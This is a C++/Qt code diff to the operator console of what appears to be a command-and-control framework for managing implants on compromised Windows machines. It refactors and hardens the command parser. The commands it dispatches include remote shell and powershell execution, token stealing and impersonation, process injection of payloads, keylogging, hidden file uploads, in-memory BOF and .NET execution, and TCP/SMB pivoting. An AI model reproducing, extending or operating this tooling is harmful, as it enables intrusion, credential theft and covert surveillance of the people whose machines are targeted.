+// Parses and dispatches one command line. The typed bar, the quick
+// actions and the viewer signals share this path, so history, the
+// per-implant log echo, dispatch matching and result rendering behave
+// identically. *agentId* empty means the currently selected implant;
+// viewer signals pass the implant they were invoked FOR explicitly so a
+// selection change mid-flight cannot retarget the command (audit §3.3).
+void MainWindow::runCommandLine(const QString &line, const QString &agentId)
+{
+    runCommandLineImpl(line, agentId.isEmpty() ? selectedAgentId() : agentId);
+}
+
+void MainWindow::runCommandLineImpl(const QString &line, const QString &agentId)
+{
+    // History (audit §7.4): EVERY command that goes out through here is
+    // recorded — typed, quick action or viewer action — so any of them
+    // can be recalled with the up-arrow. The history used to be added
+    // only on the typed path, and quick actions bypassed it.
     m_commandHistory.prepend(line);
     while (m_commandHistory.size() > 200) {
         m_commandHistory.removeLast();
     }
     m_historyPos = -1;
 
-    runCommandLine(line);
-}
-
-// Parses and dispatches one command line. The typed bar and the
-// agents-table quick actions share this path, so history, the per-implant
-// log echo, dispatch matching and result rendering behave identically.
-void MainWindow::runCommandLine(const QString &line)
-{
-    // Everything typed into the bar belongs to the selected implant's log.
-    const QString agentId = selectedAgentId();
     auto say = [this, agentId](const QString &text) {
         if (agentId.isEmpty()) {
             appendConsole(text);
@@ -2253,42 +2971,9 @@ void MainWindow::runCommandLine(const QString &line)
 
     // ---- local commands
     if (cmd == QLatin1String("help")) {
-        // Two-column table: syntax on the left, description on the
-        // right. Every description shares one column — two spaces
-        // right of the widest syntax line — and word-wraps at
-        // kDescWidth; continuation lines align under the first
-        // description character.
-        int usageWidth = 0;
-        for (const auto &row : commandSpecs) {
-            usageWidth = qMax(usageWidth,
-                              int(QString::fromLatin1(row.usage).size()));
-        }
-        const int gutter = usageWidth + 2;
-        constexpr int kDescWidth = 58;
-        QString help = QStringLiteral("commands (type into the bar, results land in "
-                                      "the console):\n");
-        // Continuation lines line up under the first description
-        // character: the row's own two-space indent plus the gutter.
-        const QString indent(gutter + 2, QLatin1Char(' '));
-        for (const auto &row : commandSpecs) {
-            const QString usage = QString::fromLatin1(row.usage);
-            const QString desc = QString::fromLatin1(row.description);
-            if (desc.isEmpty()) {
-                help += QStringLiteral("  %1\n").arg(usage);
-                continue;
-            }
-            QStringList descLines;
-            for (const QString &hard : desc.split(QLatin1Char('\n'))) {
-                wrapText(hard, kDescWidth, descLines);
-            }
-            help += QStringLiteral("  %1%2\n")
-                        .arg(usage.leftJustified(gutter), descLines.first());
-            descLines.removeFirst(); // the indented remainder below
-            for (const QString &line : descLines) {
-                help += indent + line + QLatin1Char('\n');
-            }
-        }
-        say(help.trimmed());
+        // The shared two-column table (commandReferenceText below) —
+        // the Docs menu's Command reference topic renders the same text.
+        say(commandReferenceText());
         return;
     }
     if (cmd == QLatin1String("clear")) {
@@ -2335,18 +3020,67 @@ void MainWindow::runCommandLine(const QString &line)
     }
 
     // Remember the dispatch so the server's task events for it (created /
-    // dispatched / complete) are recognised and render beacon-style. Matched
-    // by (agent, type, args) — robust against the WebSocket broadcast and
-    // the REST reply arriving in either order.
+    // dispatched / complete) are recognised and render beacon-style. The
+    // entry starts un-identified (taskId 0); the creation reply/
+    // announcement stamps it with the task's id, and completion matching
+    // prefers that exact id over the loose (agent, type, args) comparison
+    // (audit §2.2). A failed creation rolls the entry back
+    // (taskCreateFailed). The queue is deep enough that normal burst
+    // usage never silently drops an in-flight command.
     ConsoleDispatch dispatch;
     dispatch.agentId = agentId;
     dispatch.type = type;
     dispatch.args = args;
     m_consoleDispatches.append(dispatch);
-    while (m_consoleDispatches.size() > 64) {
+    while (m_consoleDispatches.size() > 256) {
         m_consoleDispatches.removeFirst();
     }
     m_api.createTask(agentId, type, args);
+}
+
+// A single-path command's argument: the raw remainder, with one pair of
+// surrounding quotes stripped when the WHOLE remainder is a single
+// quoted token. The old code shipped the raw remainder verbatim, so a
+// typed `cat "C:\my file.txt"` sent the literal quote characters to the
+// implant while `exec` (tokenized) stripped them (audit §6.11).
+static QString singlePathArg(const QString &rest)
+{
+    QString text = rest.trimmed();
+    if (text.size() >= 2) {
+        const QChar quote = text.at(0);
+        if ((quote == QLatin1Char('"') || quote == QLatin1Char('\'')) &&
+            text.endsWith(quote)) {
+            const QString inner = text.mid(1, text.size() - 2);
+            if (!inner.contains(quote)) {
+                return inner;
+            }
+        }
+    }
+    return text;
+}
+
+// Reads a local file with checked errors (audit §5.2): open failures AND
+// mid-read failures are reported. The old readAll() paths ignored
+// QFile::error() and could ship a partial or empty blob as a valid
+// upload/inject source.
+static bool readFileChecked(const QString &path, QByteArray *out,
+                            QString *error)
+{
+    QFile file{path};
+    if (!file.open(QIODevice::ReadOnly)) {
+        *error = QStringLiteral("could not read %1: %2")
+                     .arg(path, file.errorString());
+        return false;
+    }
+    *out = file.readAll();
+    if (file.error() != QFile::NoError) {
+        *error = QStringLiteral("could not read %1: %2")
+                     .arg(path, file.errorString());
+        file.close();
+        return false;
+    }
+    file.close();
+    return true;
 }
 
 // Maps one command line onto a task (type + args) — shared by
@@ -2354,6 +3088,13 @@ void MainWindow::runCommandLine(const QString &line)
 // usage error (the message is said into *agentId*'s log). The bodies are
 // the old inline chain from runCommandLine, unchanged apart from the
 // bare-bof recursion.
+//
+// TRANSACTIONAL (audit §2.1): every branch builds the task in the
+// locals below and the out-params are assigned ONLY after the whole
+// command validated. An error return therefore can never leave a
+// partial type/args behind for the caller to dispatch — the old code
+// set *type* (and half the args) before its usage checks, so e.g.
+// `keylog start 0` printed an error AND created a default keylog task.
 void MainWindow::parseCommand(const QString &line, const QString &agentId,
                               QString &type, QJsonObject &args)
 {
@@ -2365,55 +3106,92 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
         }
     };
 
+    // PID/interval-style numeric argument: positive, within the u32
+    // range the wire encodes (the server's to_u32! wraps on overflow
+    // instead of rejecting — audit §6.5).
+    auto parseU32 = [](const QString &text, qint64 *out) -> bool {
+        bool ok = false;
+        const qint64 value = text.toLongLong(&ok);
+        if (!ok || value < 1 || value > 4294967295LL) {
+            return false;
+        }
+        *out = value;
+        return true;
+    };
+
+    // Tokenize with unterminated-quote detection (audit §6.4): the old
+    // tokenizer silently accepted a dangling quote, so a malformed
+    // command line produced different arguments without a local error.
+    auto checkedTokens = [&say](const QString &rest) -> QStringList {
+        bool ok = true;
+        const QStringList tokens = tokenizeArgs(rest, &ok);
+        if (!ok) {
+            say(QStringLiteral("unterminated quote in command line"));
+        }
+        return tokens;
+    };
+
+    QString outType;
+    QJsonObject outArgs;
+
     const int space = line.indexOf(QLatin1Char(' '));
     const QString cmd =
         (space < 0 ? line : line.left(space)).toLower();
     const QString rest = space < 0 ? QString() : line.mid(space + 1).trimmed();
 
     if (cmd == QLatin1String("sysinfo") || cmd == QLatin1String("info")) {
-        type = QStringLiteral("sysinfo");
+        outType = QStringLiteral("sysinfo");
     } else if (cmd == QLatin1String("shell") || cmd == QLatin1String("powershell")) {
         if (rest.isEmpty()) {
             say(QStringLiteral("usage: %1 <command>").arg(cmd));
             return;
         }
-        type = cmd;
-        args.insert(QStringLiteral("command"), rest);
+        outType = cmd;
+        outArgs.insert(QStringLiteral("command"), rest);
     } else if (cmd == QLatin1String("exec") || cmd == QLatin1String("spawn")) {
-        const QStringList tokens = tokenizeArgs(rest);
+        const QStringList tokens = checkedTokens(rest);
         if (tokens.isEmpty()) {
             say(QStringLiteral("usage: %1 <path> [args...]").arg(cmd));
             return;
         }
-        type = cmd;
-        args.insert(QStringLiteral("path"), tokens.first());
+        outType = cmd;
+        outArgs.insert(QStringLiteral("path"), tokens.first());
         QJsonArray argList;
         for (int i = 1; i < tokens.size(); ++i) {
             argList.append(tokens.at(i));
         }
-        args.insert(QStringLiteral("args"), argList);
+        outArgs.insert(QStringLiteral("args"), argList);
     } else if (cmd == QLatin1String("spawnas")) {
-        const QStringList tokens = tokenizeArgs(rest);
-        bool ok = false;
-        const qint64 pid = tokens.isEmpty() ? 0 : tokens.first().toLongLong(&ok);
-        if (tokens.size() < 2 || !ok) {
-            say(QStringLiteral("usage: spawnas <pid> <path> [args...]"));
+        const QStringList tokens = checkedTokens(rest);
+        // `spawnas <pid>` with no path is a documented form (the server
+        // defaults the path), so the pid alone is valid.
+        qint64 pid = 0;
+        if (tokens.isEmpty() || !parseU32(tokens.first(), &pid)) {
+            say(QStringLiteral("usage: spawnas <pid> [path] [args...] — "
+                               "pid: 1-%1").arg(4294967295LL));
             return;
         }
-        type = QStringLiteral("spawnas");
-        args.insert(QStringLiteral("pid"), pid);
-        args.insert(QStringLiteral("path"), tokens.at(1));
+        if (tokens.size() == 1) {
+            outType = QStringLiteral("spawnas");
+            outArgs.insert(QStringLiteral("pid"), pid);
+            type = outType;
+            args = outArgs;
+            return;
+        }
+        outType = QStringLiteral("spawnas");
+        outArgs.insert(QStringLiteral("pid"), pid);
+        outArgs.insert(QStringLiteral("path"), tokens.at(1));
         QJsonArray argList;
         for (int i = 2; i < tokens.size(); ++i) {
             argList.append(tokens.at(i));
         }
-        args.insert(QStringLiteral("args"), argList);
+        outArgs.insert(QStringLiteral("args"), argList);
     } else if (cmd == QLatin1String("token")) {
         // Token vault (docs/protocol.md "Token vault"): the subcommand is
         // the task's action; steal's optional pid/label and impersonate's
         // 1-based slot map onto the server-validated args (routes.cr
         // validate_token_args).
-        const QStringList tokens = tokenizeArgs(rest);
+        const QStringList tokens = checkedTokens(rest);
         if (tokens.isEmpty()) {
             say(QStringLiteral("usage: token steal [pid] [label] | token "
                               "impersonate <slot> | token restore | token list"));
@@ -2426,21 +3204,36 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
                               "impersonate <slot> | token restore | token list"));
             return;
         }
-        type = QStringLiteral("token");
-        args.insert(QStringLiteral("action"), sub);
+        QString tokenType = QStringLiteral("token");
+        QJsonObject tokenArgs;
+        tokenArgs.insert(QStringLiteral("action"), sub);
         if (sub == QLatin1String("steal")) {
-            // A numeric first arg is a pid; anything else is the label.
-            bool ok = false;
-            const qint64 pid = tokens.value(1).toLongLong(&ok);
-            if (ok && pid > 0) {
-                args.insert(QStringLiteral("pid"), pid);
-                if (tokens.size() > 2) {
-                    args.insert(QStringLiteral("label"),
-                                tokens.mid(2).join(QLatin1Char(' ')));
+            // A numeric first arg is a pid — and MUST be a valid one
+            // ("token steal 0" used to fall through as a LABEL and steal
+            // the implant's own token, audit §6.5); anything else is the
+            // label.
+            const QString first = tokens.value(1);
+            if (!first.isEmpty()) {
+                bool numeric = true;
+                for (const QChar ch : first) {
+                    numeric = numeric && ch.isDigit();
                 }
-            } else if (tokens.size() > 1) {
-                args.insert(QStringLiteral("label"),
-                            tokens.mid(1).join(QLatin1Char(' ')));
+                if (numeric) {
+                    qint64 pid = 0;
+                    if (!parseU32(first, &pid)) {
+                        say(QStringLiteral("token steal: pid must be 1-%1")
+                                .arg(4294967295LL));
+                        return;
+                    }
+                    tokenArgs.insert(QStringLiteral("pid"), pid);
+                    if (tokens.size() > 2) {
+                        tokenArgs.insert(QStringLiteral("label"),
+                                          tokens.mid(2).join(QLatin1Char(' ')));
+                    }
+                } else {
+                    tokenArgs.insert(QStringLiteral("label"),
+                                      tokens.mid(1).join(QLatin1Char(' ')));
+                }
             }
         } else if (sub == QLatin1String("impersonate")) {
             bool ok = false;
@@ -2450,50 +3243,61 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
                                   "token list shows the slots"));
                 return;
             }
-            args.insert(QStringLiteral("slot"), slot);
+            tokenArgs.insert(QStringLiteral("slot"), slot);
         }
+        outType = tokenType;
+        outArgs = tokenArgs;
     } else if (cmd == QLatin1String("ls") || cmd == QLatin1String("dir")) {
-        type = QStringLiteral("dir");
-        args.insert(QStringLiteral("path"), rest); // empty = implant's cwd
+        outType = QStringLiteral("dir");
+        outArgs.insert(QStringLiteral("path"), singlePathArg(rest)); // empty = cwd
     } else if (cmd == QLatin1String("cat") || cmd == QLatin1String("type")) {
         if (rest.isEmpty()) {
             say(QStringLiteral("usage: %1 <path>").arg(cmd));
             return;
         }
-        type = QStringLiteral("type");
-        args.insert(QStringLiteral("path"), rest);
+        outType = QStringLiteral("type");
+        outArgs.insert(QStringLiteral("path"), singlePathArg(rest));
     } else if (cmd == QLatin1String("download")) {
         if (rest.isEmpty()) {
             say(QStringLiteral("usage: download <path>"));
             return;
         }
-        type = QStringLiteral("download");
-        args.insert(QStringLiteral("path"), rest);
+        outType = QStringLiteral("download");
+        outArgs.insert(QStringLiteral("path"), singlePathArg(rest));
     } else if (cmd == QLatin1String("upload")) {
-        QStringList tokens = tokenizeArgs(rest);
+        QStringList tokens = checkedTokens(rest);
         bool hidden = false;
-        if (!tokens.isEmpty() && tokens.first() == QLatin1String("--hidden")) {
-            hidden = true; // mark the written file hidden on the implant
+        bool overwrite = true;
+        while (!tokens.isEmpty() &&
+               (tokens.first() == QLatin1String("--hidden") ||
+                tokens.first() == QLatin1String("--no-overwrite"))) {
+            if (tokens.first() == QLatin1String("--hidden")) {
+                hidden = true; // mark the written file hidden on the implant
+            } else {
+                overwrite = false; // keep an existing remote file intact
+            }
             tokens.removeFirst();
         }
         if (tokens.size() < 2) {
-            say(QStringLiteral("usage: upload [--hidden] <local-file> "
-                               "<remote-path>"));
+            say(QStringLiteral("usage: upload [--hidden] [--no-overwrite] "
+                               "<local-file> <remote-path>"));
             return;
         }
+        // Read with an error check: a failed/partial read used to ride a
+        // success upload (audit §5.2).
         QFile local(tokens.first());
-        if (!local.open(QIODevice::ReadOnly)) {
-            say(QStringLiteral("could not read %1").arg(tokens.first()));
+        QByteArray raw;
+        QString readError;
+        if (!readFileChecked(tokens.first(), &raw, &readError)) {
+            say(readError);
             return;
         }
-        const QByteArray raw = local.readAll();
-        local.close();
-        type = QStringLiteral("upload");
-        args.insert(QStringLiteral("path"), tokens.at(1));
-        args.insert(QStringLiteral("data_b64"), QString::fromLatin1(raw.toBase64()));
-        args.insert(QStringLiteral("overwrite"), true);
+        outType = QStringLiteral("upload");
+        outArgs.insert(QStringLiteral("path"), tokens.at(1));
+        outArgs.insert(QStringLiteral("data_b64"), QString::fromLatin1(raw.toBase64()));
+        outArgs.insert(QStringLiteral("overwrite"), overwrite);
         if (hidden) {
-            args.insert(QStringLiteral("hidden"), true);
+            outArgs.insert(QStringLiteral("hidden"), true);
         }
     } else if (cmd == QLatin1String("del")) {
         if (rest.isEmpty()) {
@@ -2503,56 +3307,64 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
         // Dedicated task type: DeleteFileA (empty directories fall back
         // to RemoveDirectoryA); hidden/read-only attributes are cleared
         // first. The Files tab's right-click routes here too.
-        type = QStringLiteral("del");
-        args.insert(QStringLiteral("path"), rest);
+        outType = QStringLiteral("del");
+        outArgs.insert(QStringLiteral("path"), singlePathArg(rest));
     } else if (cmd == QLatin1String("cd")) {
         if (rest.isEmpty()) {
             say(QStringLiteral("usage: cd <path>"));
             return;
         }
-        type = QStringLiteral("cd");
-        args.insert(QStringLiteral("path"), rest);
+        outType = QStringLiteral("cd");
+        outArgs.insert(QStringLiteral("path"), singlePathArg(rest));
     } else if (cmd == QLatin1String("ps") || cmd == QLatin1String("privs")) {
-        type = cmd;
+        outType = cmd;
     } else if (cmd == QLatin1String("screenshot")) {
-        type = QStringLiteral("screenshot");
-        args.insert(QStringLiteral("format"), QStringLiteral("jpeg"));
-        args.insert(QStringLiteral("quality"), 75);
+        outType = QStringLiteral("screenshot");
+        outArgs.insert(QStringLiteral("format"), QStringLiteral("jpeg"));
+        outArgs.insert(QStringLiteral("quality"), 75);
     } else if (cmd == QLatin1String("sleep")) {
-        const QStringList tokens = tokenizeArgs(rest);
-        bool ok = false;
-        const qint64 seconds = tokens.isEmpty() ? 0 : tokens.first().toLongLong(&ok);
-        if (tokens.isEmpty() || !ok || seconds <= 0) {
+        const QStringList tokens = checkedTokens(rest);
+        // Strict grammar (audit §6.5): exactly one or two tokens, both
+        // in range — the old parser accepted negatives, jitter above
+        // 100 and silently ignored extra tokens.
+        if (tokens.isEmpty() || tokens.size() > 2) {
             say(QStringLiteral("usage: sleep <seconds> [jitter%]"));
             return;
         }
+        qint64 seconds = 0;
+        if (!parseU32(tokens.first(), &seconds)) {
+            say(QStringLiteral("usage: sleep <seconds> [jitter%] — "
+                               "seconds: 1-%1").arg(4294967295LL));
+            return;
+        }
         qint64 jitter = 20;
-        if (tokens.size() > 1) {
+        if (tokens.size() == 2) {
+            bool ok = false;
             jitter = tokens.at(1).toLongLong(&ok);
-            if (!ok) {
+            if (!ok || jitter < 0 || jitter > 100) {
                 say(QStringLiteral("jitter must be a number (0-100)"));
                 return;
             }
         }
-        type = QStringLiteral("sleep");
-        args.insert(QStringLiteral("seconds"), seconds);
-        args.insert(QStringLiteral("jitter"), jitter);
+        outType = QStringLiteral("sleep");
+        outArgs.insert(QStringLiteral("seconds"), seconds);
+        outArgs.insert(QStringLiteral("jitter"), jitter);
     } else if (cmd == QLatin1String("kill")) {
-        type = QStringLiteral("kill");
+        outType = QStringLiteral("kill");
     } else if (cmd == QLatin1String("killproc")) {
-        const QStringList tokens = tokenizeArgs(rest);
-        bool ok = false;
-        const qint64 pid = tokens.isEmpty() ? 0 : tokens.first().toLongLong(&ok);
-        if (tokens.size() != 1 || !ok || pid <= 0) {
-            say(QStringLiteral("usage: killproc <pid>"));
+        const QStringList tokens = checkedTokens(rest);
+        qint64 pid = 0;
+        if (tokens.size() != 1 || !parseU32(tokens.first(), &pid)) {
+            say(QStringLiteral("usage: killproc <pid> — pid: 1-%1")
+                    .arg(4294967295LL));
             return;
         }
         // Dedicated task type: the implant force-terminates the pid via
         // the WinAPI (OpenProcess + TerminateProcess) — no shell detour.
-        type = QStringLiteral("killproc");
-        args.insert(QStringLiteral("pid"), pid);
+        outType = QStringLiteral("killproc");
+        outArgs.insert(QStringLiteral("pid"), pid);
     } else if (cmd == QLatin1String("inject")) {
-        const QStringList tokens = tokenizeArgs(rest);
+        const QStringList tokens = checkedTokens(rest);
         bool ok = false;
         if (tokens.size() != 3) {
             say(QStringLiteral("usage: inject <method> <pid> <payload_id|file>"));
@@ -2572,15 +3384,17 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
                     .arg(method, kInjectMethods.join(QStringLiteral(", "))));
             return;
         }
-        const qint64 pid = tokens.at(1).toLongLong(&ok);
-        if (!ok || pid <= 0) {
-            say(QStringLiteral("pid must be a positive integer"));
+        qint64 pid = 0;
+        if (!parseU32(tokens.at(1), &pid)) {
+            say(QStringLiteral("pid must be an integer 1-%1")
+                    .arg(4294967295LL));
             return;
         }
         const QString source = tokens.at(2);
-        type = QStringLiteral("inject");
-        args.insert(QStringLiteral("method"), method);
-        args.insert(QStringLiteral("pid"), pid);
+        QString injectType = QStringLiteral("inject");
+        QJsonObject injectArgs;
+        injectArgs.insert(QStringLiteral("method"), method);
+        injectArgs.insert(QStringLiteral("pid"), pid);
         bool numeric = !source.isEmpty();
         for (const QChar ch : source) {
             numeric = numeric && ch.isDigit();
@@ -2590,28 +3404,32 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
             // Numeric token: a payload id (the server reads that
             // payload's built 'bin' artifact at dispatch time).
             const qint64 payloadId = source.toLongLong();
-            args.insert(QStringLiteral("payload_id"), payloadId);
+            injectArgs.insert(QStringLiteral("payload_id"), payloadId);
             sourceDesc = QStringLiteral("payload %1").arg(payloadId);
         } else {
-            // Otherwise a local blob file, shipped like `upload`.
-            QFile local(source);
-            if (!local.open(QIODevice::ReadOnly)) {
-                say(QStringLiteral("could not read %1").arg(source));
+            // Otherwise a local blob file, shipped like `upload`. The
+            // read is checked BEFORE the task is built (audit §2.1: the
+            // old code set the type first, so an unreadable blob left a
+            // half-task that the server rejected for a missing source).
+            QByteArray raw;
+            QString readError;
+            if (!readFileChecked(source, &raw, &readError)) {
+                say(readError);
                 return;
             }
-            const QByteArray raw = local.readAll();
-            local.close();
-            args.insert(QStringLiteral("data_b64"),
-                        QString::fromLatin1(raw.toBase64()));
+            injectArgs.insert(QStringLiteral("data_b64"),
+                              QString::fromLatin1(raw.toBase64()));
             sourceDesc = QStringLiteral("file %1").arg(source);
         }
+        outType = injectType;
+        outArgs = injectArgs;
         // Explicit dispatch confirmation so the method, the target and
         // the blob's origin are visible before the result lands (the
         // task's own output arrives in this same log later).
         say(QStringLiteral("inject: %1 -> PID %2 (%3)")
                 .arg(method, QString::number(pid), sourceDesc));
     } else if (cmd == QLatin1String("keylog")) {
-        const QStringList tokens = tokenizeArgs(rest);
+        const QStringList tokens = checkedTokens(rest);
         if (tokens.isEmpty()) {
             say(QStringLiteral("usage: keylog start|stop|flush [interval]"));
             return;
@@ -2628,42 +3446,78 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
         // reports the delta since the last report, stop tears the
         // capture down and reports the FULL buffer. Auto-flush deltas
         // keep riding the start task's result stream once it is done.
-        type = QStringLiteral("keylog");
-        args.insert(QStringLiteral("action"), action);
+        QString keylogType = QStringLiteral("keylog");
+        QJsonObject keylogArgs;
+        keylogArgs.insert(QStringLiteral("action"), action);
         if (action == QLatin1String("start") && tokens.size() > 1) {
-            bool ok = false;
-            const qint64 interval = tokens.at(1).toLongLong(&ok);
-            if (tokens.size() > 2 || !ok || interval <= 0) {
+            qint64 interval = 0;
+            if (tokens.size() > 2 || !parseU32(tokens.at(1), &interval)) {
                 say(QStringLiteral("usage: keylog start [interval] — "
-                                   "interval: auto-flush seconds "
-                                   "(omit: flush/stop only)"));
+                                   "interval: auto-flush seconds, 1-%1 "
+                                   "(omit: flush/stop only)")
+                        .arg(4294967295LL));
                 return;
             }
-            args.insert(QStringLiteral("interval"), interval);
+            keylogArgs.insert(QStringLiteral("interval"), interval);
+        } else if (tokens.size() > 1) {
+            say(QStringLiteral("usage: keylog start [interval] — the "
+                               "interval applies to `start` only"));
+            return;
         }
+        outType = keylogType;
+        outArgs = keylogArgs;
     } else if (cmd == QLatin1String("pivot")) {
-        const QStringList tokens = tokenizeArgs(rest);
-        if (tokens.isEmpty() || tokens.size() > 2) {
-            say(QStringLiteral("usage: pivot <port> [bind]"));
+        const QStringList tokens = checkedTokens(rest);
+        const QString usage = QStringLiteral(
+            "usage: pivot tcp <port> [bind] | pivot smb <local-pipe> [--allow-all]");
+        if (tokens.size() < 2) {
+            say(usage);
             return;
         }
-        bool ok = false;
-        const qint64 port = tokens.first().toLongLong(&ok);
-        if (!ok || port < 1 || port > 65535) {
-            say(QStringLiteral("usage: pivot <port> [bind] — port: 1-65535"));
+        const QString mode = tokens.first().toLower();
+        outType = QStringLiteral("pivot");
+        if (mode == QLatin1String("tcp")) {
+            if (tokens.size() > 3) {
+                say(usage);
+                return;
+            }
+            bool ok = false;
+            const qint64 port = tokens.at(1).toLongLong(&ok);
+            if (!ok || port < 1 || port > 65535) {
+                say(QStringLiteral("usage: pivot tcp <port> [bind] — port: 1-65535"));
+                return;
+            }
+            outArgs.insert(QStringLiteral("type"), QStringLiteral("tcp"));
+            outArgs.insert(QStringLiteral("port"), port);
+            if (tokens.size() > 2) {
+                outArgs.insert(QStringLiteral("bind"), tokens.at(2));
+            }
+        } else if (mode == QLatin1String("smb")) {
+            if (tokens.size() > 3 ||
+                (tokens.size() == 3 && tokens.at(2) != QLatin1String("--allow-all"))) {
+                say(usage);
+                return;
+            }
+            const QString pipe = tokens.at(1).trimmed();
+            if (pipe.isEmpty() || pipe.size() > 256 ||
+                pipe.contains(QChar('\n')) || pipe.contains(QChar('\r'))) {
+                say(QStringLiteral("pivot smb requires a local pipe path of at "
+                                   "most 256 characters"));
+                return;
+            }
+            outArgs.insert(QStringLiteral("type"), QStringLiteral("smb"));
+            outArgs.insert(QStringLiteral("pipe"), pipe);
+            if (tokens.size() == 3) {
+                outArgs.insert(QStringLiteral("allow_all"), true);
+            }
+        } else {
+            say(usage);
             return;
         }
-        // Dedicated task type (implant/src/pivot.c): starts the relay
-        // listener on the port. The server maps port->TK_PID and
-        // bind->TK_PATH (docs/protocol.md "Pivoting"); a bad bind
-        // charset 400s at creation like every other typed task.
-        type = QStringLiteral("pivot");
-        args.insert(QStringLiteral("port"), port);
-        if (tokens.size() > 1) {
-            args.insert(QStringLiteral("bind"), tokens.at(1));
-        }
+        // The server validates and serializes the typed pivot args. SMB is
+        // deliberately a pivot-only child transport, never an HTTP fallback.
     } else if (cmd == QLatin1String("bof")) {
-        const QStringList tokens = tokenizeArgs(rest);
+        const QStringList tokens = checkedTokens(rest);
         if (tokens.isEmpty()) {
             // Bare "bof": fall back to the BOFs tab's selected row, so the
             // operator can run what they are looking at without retyping.
@@ -2678,31 +3532,33 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
             // echoes the typed line; no second echo here — and a
             // timeloop inner command resolves the same way).
             parseCommand(QStringLiteral("bof %1")
-                             .arg(QString::number(selected.value(QStringLiteral("id"))
-                                                      .toDouble(),
-                                                  'f', 0)),
+                             .arg(QString::number(jsonId(selected.value(
+                                 QStringLiteral("id"))))),
                          agentId, type, args);
             return;
         }
-        // Resolve <name-or-id> to a stored bof id. Numeric tokens are ids
-        // (the server re-checks the row at creation); anything else is a
-        // name looked up in the cached list — a miss asks for a refresh so
-        // a just-uploaded object resolves on the second try.
+        // Resolve <name-or-id> to a stored bof id. NAME FIRST (audit
+        // §6.4): a stored object named "123" used to be addressed as id
+        // 123 — a different record — whenever such an id existed; the
+        // cached name list wins, and only a miss falls through to the
+        // numeric-id reading (the server re-checks the row at creation).
         const QString source = tokens.first();
-        bool ok = false;
-        const qint64 bofId = source.toLongLong(&ok);
-        qint64 resolvedId = ok && bofId > 0 ? bofId : 0;
+        qint64 resolvedId = 0;
         QString resolvedName;
+        for (const QJsonValue &value : m_bofs) {
+            const QJsonObject bof = value.toObject();
+            if (bof.value(QStringLiteral("name")).toString() != source) {
+                continue;
+            }
+            resolvedId = jsonId(bof.value(QStringLiteral("id")));
+            resolvedName = source;
+            break;
+        }
         if (resolvedId == 0) {
-            for (const QJsonValue &value : m_bofs) {
-                const QJsonObject bof = value.toObject();
-                if (bof.value(QStringLiteral("name")).toString() != source) {
-                    continue;
-                }
-                resolvedId = static_cast<qint64>(
-                    bof.value(QStringLiteral("id")).toDouble());
-                resolvedName = source;
-                break;
+            bool ok = false;
+            const qint64 bofId = source.toLongLong(&ok);
+            if (ok && bofId > 0) {
+                resolvedId = bofId;
             }
         }
         if (resolvedId == 0) {
@@ -2722,8 +3578,8 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
         // (TK_PATH at dispatch, the dotnet-mode precedent); it is
         // omitted entirely when every token was bare, so the string-only
         // wire shape is unchanged.
-        type = QStringLiteral("bof");
-        args.insert(QStringLiteral("bof_id"), resolvedId);
+        outType = QStringLiteral("bof");
+        outArgs.insert(QStringLiteral("bof_id"), resolvedId);
         if (tokens.size() > 1) {
             QJsonArray argList;
             QString format;
@@ -2747,16 +3603,17 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
                 argList.append(token);
                 format.append(field.isNull() ? QLatin1Char('z') : field);
             }
-            args.insert(QStringLiteral("args"), argList);
+            outArgs.insert(QStringLiteral("args"), argList);
             if (typed) {
-                args.insert(QStringLiteral("format"), format);
+                outArgs.insert(QStringLiteral("format"), format);
             }
         }
         say(QStringLiteral("bof: %1 (%2)")
-                .arg(resolvedName.isEmpty() ? QString::number(resolvedId) : resolvedName,
+                .arg(resolvedName.isEmpty() ? QString::number(resolvedId)
+                                            : resolvedName,
                      QString::number(resolvedId)));
     } else if (cmd == QLatin1String("dotnet")) {
-        const QStringList tokens = tokenizeArgs(rest);
+        const QStringList tokens = checkedTokens(rest);
         // The mode is ALWAYS explicit (no silent fallback - the executors
         // are completely different: in-process CLR hosting vs a spawned
         // process), so a bare `dotnet <name>` or a missing/bad mode shows
@@ -2768,26 +3625,49 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
             return;
         }
         const QString mode = tokens.first();
-        if (tokens.size() < 2) {
-            say(QStringLiteral("usage: dotnet inline|subproc <name[@version]-or-id> [args...] — "
-                               "or select a file in the Dotnet tab"));
+        QString source;
+        if (tokens.size() >= 2) {
+            source = tokens.at(1);
+        } else {
+            // No name token: fall back to the Dotnet tab's selected row —
+            // the bof parser has had this since forever and the usage
+            // text promised it (audit §6.4).
+            const QJsonObject selected = selectedArtifactRecord(m_dotnetsTable);
+            if (selected.isEmpty()) {
+                say(QStringLiteral("usage: dotnet inline|subproc "
+                                   "<name[@version]-or-id> [args...] — or "
+                                   "select a file in the Dotnet tab"));
+                return;
+            }
+            parseCommand(QStringLiteral("dotnet %1 %2")
+                             .arg(mode,
+                                  QString::number(jsonId(selected.value(
+                                      QStringLiteral("id"))))),
+                         agentId, type, args);
             return;
         }
-        // Resolve <name[@version]-or-id> to a stored dotnet id. Numeric
-        // tokens are ids (the server re-checks the row at creation);
-        // anything else is a cached name, optionally qualified with its
-        // .NET version when the same tool is stored for several runtimes.
-        // A bare name still matches the first cached row; a miss asks for a
-        // refresh so a just-uploaded file resolves on the second try.
-        const QString source = tokens.at(1);
-        bool ok = false;
-        const qint64 dotnetId = source.toLongLong(&ok);
-        qint64 resolvedId = ok && dotnetId > 0 ? dotnetId : 0;
+        // Resolve <name[@version]-or-id> to a stored dotnet id. NAME
+        // FIRST (audit §6.4): the full source is matched against cached
+        // names before any @-splitting (a legal name CONTAINING "@" was
+        // otherwise unaddressable except by numeric id), then the
+        // name@version split, then the numeric-id reading.
+        qint64 resolvedId = 0;
         QString resolvedName;
-        const int separator = source.lastIndexOf(QLatin1Char('@'));
-        const QString sourceName = separator < 0 ? source : source.left(separator);
-        const QString sourceVersion = separator < 0 ? QString() : source.mid(separator + 1);
+        for (const QJsonValue &value : m_dotnets) {
+            const QJsonObject dotnet = value.toObject();
